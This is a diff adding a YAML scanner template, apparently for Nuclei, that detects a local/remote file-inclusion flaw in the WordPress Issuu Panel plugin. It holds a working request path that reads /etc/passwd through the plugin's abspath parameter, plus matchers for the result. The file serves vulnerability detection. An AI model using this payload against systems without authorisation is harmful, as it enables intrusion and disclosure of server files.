@@ -1,0 +1,27 @@
+id: issuu-panel-lfi
+info:
+  name: Wordpress Plugin Issuu Panel Remote/Local File Inclusion
+  severity: high
+  tags:
+  - wp-plugin
+  - wordpress
+  - lfi
+  - rfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/issuu-panel/menu/documento/requests/ajax-docs.php?abspath=%2Fetc%2Fpasswd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
